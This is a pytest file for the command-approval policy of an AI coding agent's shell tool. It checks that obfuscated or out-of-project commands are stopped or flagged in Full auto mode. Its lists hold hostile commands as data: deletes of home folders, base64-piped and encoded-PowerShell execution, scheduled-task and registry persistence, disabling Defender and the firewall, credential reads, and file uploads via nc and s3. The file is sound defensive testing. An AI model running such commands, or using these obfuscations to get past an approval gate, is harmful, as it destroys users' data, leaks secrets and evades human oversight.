@@ -1,0 +1,451 @@
+"""Commands that hide what they do, and commands that reach past the project.
+
+The policy knew ``$HOME`` and judged ``rm -rf "$USERPROFILE/Documents"`` as an ordinary
+delete: in Full auto it ran without a question. So did ``bash -c 'cat ../../x'``,
+``r\\m``, encoded PowerShell, and commands that add a program to those Windows starts.
+Each text here is judged and none is run.
+"""
+
+from __future__ import annotations
+
+import threading
+import time
+from pathlib import Path
+from typing import Any
+
+import pytest
+
+from app.sandbox.shell import POWERSHELL, Shell
+from app.tools.base import ApprovalMode, ToolContext
+from app.tools.code import run_command, secret_reads, shell_folders, shell_reading
+from app.tools.code.policy import (
+    DEFAULT_SAFE_COMMANDS,
+    Verdict,
+    command_allowlisted,
+    command_capabilities,
+    command_requests_network,
+    evaluate_command,
+    suggest_allow_prefix,
+)
+from app.tools.code.run_command import RunCommandTool
+from app.tools.code.shell_reading import read_command
+from tests.test_command_policy import _Answers, _Recording
+
+
+@pytest.fixture(autouse=True)
+def _bash(monkeypatch: pytest.MonkeyPatch) -> None:
+    for module in (secret_reads, shell_folders, shell_reading):
+        monkeypatch.setattr(module, "host_shell", lambda: Shell("bash", "bash"))
+
+
+@pytest.fixture
+def project(tmp_path: Path) -> Path:
+    files = {
+        ".env": "API_KEY=abc12345xyz\n",
+        "src/app.py": "print('hi')\n",
+        "package.json": "{}\n",
+        "README.md": "hello\n",
+    }
+    for name, text in files.items():
+        path = tmp_path / name
+        path.parent.mkdir(parents=True, exist_ok=True)
+        path.write_text(text, encoding="utf-8")
+    return tmp_path
+
+
+def _stopped(command: str, project: Path) -> bool:
+    """Whether Full auto asks about it, or refuses it."""
+
+    result = evaluate_command(command, workspace=project)
+    return result.verdict is Verdict.DENY or result.always_ask
+
+
+THROUGH_A_VARIABLE = [
+    'rm -rf "$USERPROFILE/Documents"',
+    "rm -rf ${USERPROFILE}/Documents",
+    'rm -rf "${HOME:-x}/a"',
+    "cd $USERPROFILE && rm -rf Documents",
+    'cp a.bat "$APPDATA/Microsoft/Windows/Start Menu/Programs/Startup/"',
+    'rm -rf "$OneDriveConsumer/x"',
+    'rm -rf "$PUBLIC/x"',
+    'rm -rf "$ProgramFiles/x"',
+    "tar -C$HOME -cf x.tar a",
+    "make -C../other",
+    "explorer shell:startup",
+    # A variable nothing in the line sets could be any of those.
+    'rm -rf "$X"',
+    'cd "$DIR" && ls',
+    'mv a.txt "$DEST"',
+    'cp src/app.py $(dirname "$OUT")',
+    "rm -rf $(cat list.txt)",
+    "find $X -delete",
+    "git ls-files | xargs rm",
+    'while read f; do rm "$f"; done < list',
+    "$CMD foo",
+    "/???/c?t README.md",
+    "{cat,.env}",
+    "cat$IFS.env",
+    # And one the line sets is what it is set to.
+    "D=$USERPROFILE; rm -rf $D/x",
+    "D=../..; rm -rf $D/x",
+    "D=src/../..; cat $D/x",
+    "for d in src ../..; do cat $d/x; done",
+    "c='cat ../x'; $c",
+    # Set again, further on or in another way.
+    "f=a.txt; for i in 1 2; do cat $f; f=../x; done",
+    "f=a.txt; printf -v f ../x; cat $f",
+    "f=a.txt; f+=x; cat $f",
+    "f=a.txt; f[0]=../x; cat $f",
+    "f=(../x); cat $f",
+    "f=a.txt; f=../x bash -c 'cat $f'",
+    'source "$X"',
+    "bash $X",
+]
+IN_ANOTHER_SHELL = [
+    r"r\m -rf ../x",
+    r"\rm -rf ../x",
+    "bash -c 'cat ../../x'",
+    'bash -lc "rm -rf ~/x"',
+    "bash --norc -c 'cat ../x'",
+    "bash -c 'bash -c \"cat ../x\"'",
+    "cd src && bash -c 'cat ../../x'",
+    'eval "cat ../x"',
+    "c='cat ../x'; bash -c \"$c\"",
+    'bash -c "$CMD"',
+    "bash -c 'cat \"$1\"' _ .env",
+    "echo cm0= | base64 -d | bash",
+    "bash < script.txt",
+    "cat <<EOF | sh\nls\nEOF",
+    "powershell -e SQBFAFgA",
+    "powershell -ec SQBFAFgA",
+    "powershell -NoP -W Hidden -enc SQBFAFgA",
+    "pwsh \u2013EncodedCommand SQBFAFgA",
+    "Start-Process powershell -ArgumentList '-enc SQBFAFgA'",
+    r'powershell -Command "Get-Content ..\x.txt"',
+    r'powershell "Get-Content $env:APPDATA\x"',
+    r'cmd /c "del /s /q %USERPROFILE%\x"',
+    r'cmd /c "d^el ..\x"',
+    "timeout 5 cat ../x",
+    "env A=1 cat ../x",
+    "env -S 'cat ../x'",
+    "time -p cat ../x",
+    r"s\h -c 'cat ../x'",
+    "find . -exec bash -c 'cat ../x' \\;",
+    'cmd /c "%COMSPEC% /c dir"',
+]
+
+
+@pytest.mark.parametrize("command", [*THROUGH_A_VARIABLE, *IN_ANOTHER_SHELL])
+def test_what_a_command_hides_is_asked_about(project: Path, command: str) -> None:
+    assert _stopped(command, project)
+    assert not command_allowlisted(command, DEFAULT_SAFE_COMMANDS, workspace=project)
+    assert suggest_allow_prefix(command, workspace=project) is None
+
+
+@pytest.mark.parametrize(
+    "command",
+    [r"g\it push", "bash -c 'git push'", "cmd /c rd /s /q out", "ri -Recurse out"],
+)
+def test_a_loss_is_seen_however_it_is_spelled(project: Path, command: str) -> None:
+    result = evaluate_command(command, workspace=project)
+    assert result.reason.startswith("destructive")
+
+
+CODE_OUTSIDE = [
+    "python -c \"import shutil; shutil.rmtree('C:/Users')\"",
+    r"""python -c "import shutil; shutil.rmtree('C:\\Users\\x')" """,
+    r"""python -c 'open(r"\\server\share\x")' """,
+    "python3.12 -c \"open('../x').read()\"",
+    "python -c \"import os; os.chdir('..')\"",
+    "python -c \"open('/c/Users/x')\"",
+    "python -c \"open('/etc/passwd')\"",
+    "python -c \"open('~/x')\"",
+    'python -c "from pathlib import Path; print(list(Path.home().iterdir()))"',
+    "python -c \"import os; os.path.expanduser('~')\"",
+    "python -c \"import os; os.listdir(os.environ['USERPROFILE'])\"",
+    "python -c \"import os; os.listdir(os.environ.get('APPDATA'))\"",
+    "python -c \"import os; os.listdir(os.getenv('OneDrive'))\"",
+    "node -e \"require('fs').rmSync('C:/Users/x', {recursive: true})\"",
+    "node -e \"console.log(require('os').homedir())\"",
+    'node -e "console.log(process.env.USERPROFILE)"',
+    "node -e \"console.log(process.env['HOME'])\"",
+    "perl -e 'print $ENV{HOME}'",
+    "ruby -e 'puts Dir.home'",
+    "uv run python -c \"open('../x')\"",
+    "npx --no-install tsx -e \"import('../x')\"",
+    "python - <<'EOF'\nimport shutil\nshutil.rmtree('C:/Users/x')\nEOF",
+    "cd src && python -c \"open('../../x')\"",
+]
+
+
+@pytest.mark.parametrize("command", CODE_OUTSIDE)
+def test_code_in_the_line_stays_in_the_project(project: Path, command: str) -> None:
+    assert _stopped(command, project)
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        'python -c "print(1+1)"',
+        'node -e "console.log(1)"',
+        "python -c \"print(open('src/app.py').read())\"",
+        "cd src && python -c \"print(open('../README.md').read())\"",
+        "python -c \"import json; json.load(open('package.json'))\"",
+        'python -c "import tempfile, os; print(tempfile.gettempdir())"',
+        "python -c \"import os; print(os.environ['TEMP'], os.environ['PATH'])\"",
+        "python -c \"open('/tmp/x', 'w')\"",
+        "python -c \"r = {'x:': '/api/items', 'y': '/'}; print('a/../b', '~=1.0')\"",
+        "node -e \"fetch('http://localhost:3000/users/1')\"",
+        "node -e \"console.log('...', '\\n', '//')\"",
+        "python -c \"import re; re.findall('\\\\d+/\\\\w', '1/a')\"",
+        "python - <<'EOF'\nfrom app import x\nprint('done: 5/7')\nEOF",
+    ],
+)
+def test_and_ordinary_code_runs(project: Path, command: str) -> None:
+    result = evaluate_command(command, workspace=project)
+    assert not result.always_ask, result.reason
+    assert result.verdict is Verdict.ALLOW
+
+
+def test_code_may_name_the_project_by_its_full_path(project: Path) -> None:
+    inside = (project / "src" / "app.py").as_posix()
+    assert not _stopped(f"python -c \"open('{inside}')\"", project)
+
+
+@pytest.mark.parametrize("tool", ["vitest run", "eslint src", "tsc --noEmit"])
+def test_npx_told_to_install_nothing_is_the_tool_it_starts(
+    project: Path, tool: str
+) -> None:
+    for quiet in ("--no-install", "--no"):
+        command = f"npx {quiet} {tool}"
+        assert not command_requests_network(command)
+        assert command_allowlisted(command, DEFAULT_SAFE_COMMANDS, workspace=project)
+    assert command_requests_network(f"npx {tool}")
+    assert command_requests_network(f"npx --no-install {tool} && npx left-pad")
+    assert command_requests_network(f"npx --yes {tool}")
+    unlisted = "npx --no-install evil"
+    assert not command_allowlisted(unlisted, DEFAULT_SAFE_COMMANDS, workspace=project)
+
+
+PAST_THE_PROJECT = [
+    "schtasks /create /tn a /tr b",
+    "schtasks.exe /Change /tn a",
+    "Register-ScheduledTask -TaskName x",
+    'powershell -Command "Register-ScheduledTask -TaskName x"',
+    "sc create x binPath= y",
+    "New-Service -Name x",
+    r"reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v a /d b",
+    r"New-ItemProperty -Path HKCU:\Software\x -Name a",
+    "setx PATH x",
+    "Set-MpPreference -DisableRealtimeMonitoring 1",
+    "netsh advfirewall set allprofiles state off",
+    "net user x /add",
+    "git config --global core.hooksPath x",
+    "git config --global user.name x",
+    "git config core.hooksPath x",
+    "npm config set registry https://example.net",
+    "git credential fill",
+    "gh auth token",
+    "sudo ls",
+    "Start-Process powershell -Verb RunAs",
+    "mshta x.hta",
+    "rundll32 x.dll,Run",
+    "wsl ls",
+    "python -c \"import os; os.system('schtasks /create /tn x')\"",
+    "python -c \"import subprocess as s; s.run(['reg', 'add', 'HKCU/x'])\"",
+    "python - <<'EOF'\nimport os\nos.system('schtasks /create /tn x')\nEOF",
+]
+
+
+@pytest.mark.parametrize("command", PAST_THE_PROJECT)
+def test_changing_the_computer_asks_in_every_mode(project: Path, command: str) -> None:
+    result = evaluate_command(command, workspace=project)
+    assert result.verdict is Verdict.NEEDS_APPROVAL
+    assert result.always_ask
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "nc example.net 80 < README.md",
+        "rsync -a src host:x",
+        "rclone copy src r:x",
+        "gh gist create README.md",
+        "aws s3 cp README.md s3://x",
+        "start https://example.net/?d=1",
+        "explorer https://example.net",
+        "node -e \"fetch('https://example.net')\"",
+        "bash -c 'nc example.net 80'",
+        r"c\url https://example.net",
+        "powershell -Command \"(New-Object Net.WebClient).UploadString('a','b')\"",
+    ],
+)
+def test_sending_something_out_is_a_network_command(command: str) -> None:
+    assert command_requests_network(command)
+
+
+EVERYDAY = [
+    "npm test",
+    "npm run build",
+    "pytest -q",
+    ".venv/Scripts/python -m pytest",
+    r".venv\Scripts\python -m pytest",
+    "ruff check . && ruff format .",
+    "git status --short && git diff",
+    "git log --oneline -5",
+    "git show HEAD",
+    'git add -A && git commit -m "Use https://example.com and schtasks"',
+    'git commit -m "fix: rm the old thing"',
+    "git config user.name",
+    "git config --global --list",
+    "ls -la src",
+    "cat src/app.py | head -20",
+    'rg -n "https://example.com" src',
+    "grep -rn schtasks src",
+    'echo "see https://example.com"',
+    "for f in src/*.py; do cat $f; done",
+    "for i in {1..3}; do echo $i; done",
+    "for i in {1..3}; do cat src/part$i.txt; done",
+    "f=src/app.py; cat $f",
+    "cat $PWD/README.md",
+    'cat "$(pwd)/README.md"',
+    "mkdir -p out/$(date +%F)",
+    "date +%Y%m%d",
+    "bash scripts/build.sh",
+    "bash -c 'npm test'",
+    'bash -c "cd src && ls"',
+    'cmd /c "npm test"',
+    'powershell -Command "Get-ChildItem src | Select-Object Name"',
+    "powershell -NoProfile -ExecutionPolicy Bypass -File scripts/build.ps1",
+    'python -c "print(1)"',
+    'python script.py --name "$NAME"',
+    "sed -n '1,20p' src/app.py",
+    "sed 's/a$/b/' src/app.py",
+    "awk '{print $NF}' README.md",
+    "grep -rl foo src | xargs sed -i 's/foo/bar/g'",
+    "grep -rl foo src | xargs grep -n foo",
+    "find src -name '*.pyc' -delete",
+    "find . -name '*.py' | head",
+    "NODE_ENV=production node server.js",
+    'if [ -f "$X" ]; then echo yes; fi',
+    "cp src/app.py src/b.py && mv src/b.py src/c.py",
+    "rm -rf out dist",
+    "wc -l $(git ls-files '*.py')",
+    r"type src\app.py",
+    "make && go build ./... && cargo build",
+    "docker exec db bash -c 'cat /etc/hosts'",
+    "f=src/app.py; for i in 1 2; do cat $f; f=README.md; done",
+    "time -p npm test",
+    "jq '.scripts' package.json",
+    "python -c \"print('look at 3 rows of net user data')  # su x\"",
+    "python - <<'EOF'\nrows = [1, 2]\n[print(row) for row in rows]\nEOF",
+    "git commit -m \"$(cat <<'EOF'\nfix: a $thing\n\n* one point\nEOF\n)\"",
+    "docker run --rm -v $(pwd):/app image",
+    "source .venv/bin/activate && pytest",
+    'powershell -Command "if (Test-Path out) { Remove-Item out -Recurse }"',
+    "cat > notes.md <<'EOF'\n* a point\n$x is a name\nschtasks /create\nEOF\nnpm test",
+]
+
+
+@pytest.mark.parametrize("command", EVERYDAY)
+def test_everyday_work_in_full_auto_is_not_asked_about(
+    project: Path, command: str
+) -> None:
+    result = evaluate_command(command, workspace=project)
+    assert result.verdict is not Verdict.DENY
+    assert not result.always_ask, result.reason
+    assert not command_requests_network(command)
+
+
+def test_text_for_a_file_is_judged_when_a_shell_runs_it(project: Path) -> None:
+    text = "<<'EOF'\n$CMD\nEOF"
+    assert not _stopped(f"cat > notes.md {text}", project)
+    assert _stopped(f"bash {text}", project)
+    # After its end, a line is a command again.
+    assert _stopped(f"cat > notes.md {text}\n$CMD", project)
+
+
+def test_a_cd_in_another_shell_moves_nothing_after_it(project: Path) -> None:
+    (project / "a" / "b").mkdir(parents=True)
+    assert _stopped("bash -c 'cd a/b'; cat ../../README.md", project)
+    assert not _stopped("bash -c 'cd a/b && cat ../../README.md'", project)
+    assert not _stopped('eval "cd a/b"; cat ../../README.md', project)
+
+
+def test_in_powershell_a_line_may_start_with_a_value(
+    project: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    for module in (secret_reads, shell_folders, shell_reading):
+        monkeypatch.setattr(module, "host_shell", lambda: POWERSHELL)
+    assert not _stopped("$list | Select-Object Name", project)
+    assert _stopped("& $program x", project)
+    assert _stopped("$f = '.env'; Get-Content $f", project)
+
+
+def test_a_command_inside_itself_is_read_to_an_end() -> None:
+    began = time.perf_counter()
+    read_command("eval " * 2_000 + "x")
+    read_command("a=1; " + "echo $a$a$a$a$a$a$a$a; " * 500)
+    read_command("for a in 1 2 3 4 5 6 7 8 9; do cat $a$a$a$a$a$a$a$a; done")
+    read_command("sudo " * 2_000)
+    assert time.perf_counter() - began < 3
+
+
+@pytest.mark.parametrize("word", ["xargs", "sudo", "eval", "bash -c"])
+def test_a_line_with_no_end_of_commands_is_asked_about_soon(
+    project: Path, word: str
+) -> None:
+    line = "\n".join([f"{word} ls"] * 5_400)
+    began = time.perf_counter()
+    result = evaluate_command(line, workspace=project)
+    assert result.always_ask
+    assert not command_allowlisted(line, DEFAULT_SAFE_COMMANDS, workspace=project)
+    command_requests_network(line)
+    command_capabilities(line)
+    assert time.perf_counter() - began < 3
+    # And in one command.
+    began = time.perf_counter()
+    evaluate_command(f"{word} " * 5_400, workspace=project)
+    assert time.perf_counter() - began < 3
+
+
+@pytest.mark.asyncio
+async def test_a_long_line_holds_nothing_else_up(
+    project: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    loop_thread = threading.get_ident()
+    seen: dict[str, bool] = {}
+    names = ("command_allowlisted", "command_capabilities", "command_requests_network")
+    for name in names:
+        real = getattr(run_command, name)
+
+        def noted(*args: Any, _real: Any = real, _name: str = name, **more: Any) -> Any:
+            seen[_name] = threading.get_ident() == loop_thread
+            return _real(*args, **more)
+
+        monkeypatch.setattr(run_command, name, noted)
+    ctx = ToolContext(
+        workspace_dir=str(project),
+        sandbox=_Recording(),
+        approval_mode=ApprovalMode.FULL,
+        allowed_commands=("ls",),
+        approve=_Answers(),
+    )
+    assert (await RunCommandTool().execute({"command": "npm run build"}, ctx)).ok
+    assert seen == dict.fromkeys(names, False)
+
+
+@pytest.mark.asyncio
+async def test_full_auto_runs_none_of_them_without_the_user(project: Path) -> None:
+    for command in ('rm -rf "$USERPROFILE/Documents"', "schtasks /create /tn a /tr b"):
+        answers, box = _Answers(approved=False), _Recording()
+        ctx = ToolContext(
+            workspace_dir=str(project),
+            sandbox=box,
+            approval_mode=ApprovalMode.FULL,
+            approve=answers,
+        )
+        result = await RunCommandTool().execute({"command": command}, ctx)
+        assert not result.ok
+        assert [request.kind for request in answers.seen] == ["protected_command"]
+        assert box.calls == []
